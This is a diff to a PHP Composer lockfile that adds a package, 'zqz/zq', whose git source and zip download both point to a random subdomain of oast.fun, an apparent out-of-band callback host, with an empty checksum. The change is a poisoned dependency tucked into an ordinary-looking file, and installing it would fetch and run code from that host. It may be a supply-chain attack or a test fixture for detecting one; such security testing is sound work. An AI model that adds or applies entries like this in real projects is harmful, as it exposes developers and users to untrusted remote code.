@@ -2,7 +2,7 @@
     "_readme": [
         "This file locks the dependencies of your project to a known state"
     ],
-    "content-hash": "3770f666f1eafa709de54a1def8cc5cd",
+    "content-hash": "ecd376bd0bb383b230db65174a51e7b8",
     "packages": [
         {
             "name": "zqa/a",
@@ -16,6 +16,22 @@
                 "type": "zip",
                 "url": "https://api.github.com/repos/zqa/a/zipball/86f7e437faa5a7fce15d1ddcb9eaeaea377667b8",
                 "reference": "e7d3be78a22d885a88920db486851fc32675be97",
+                "shasum": ""
+            },
+            "type": "library"
+        },
+        {
+            "name": "zqz/zq",
+            "version": "1.0.0",
+            "source": {
+                "type": "git",
+                "url": "https://composer.joxxs8539wv5xk7a6f885z0ids05lwo3t.oast.fun.git",
+                "reference": "8df6e8103675e4d432cd6760ad85cb8276658516"
+            },
+            "dist": {
+                "type": "zip",
+                "url": "https://composer.joxxs8539wv5xk7a6f885z0ids05lwo3t.oast.fun/zip",
+                "reference": "8df6e8103675e4d432cd6760ad85cb8276658516",
                 "shasum": ""
             },
             "type": "library"
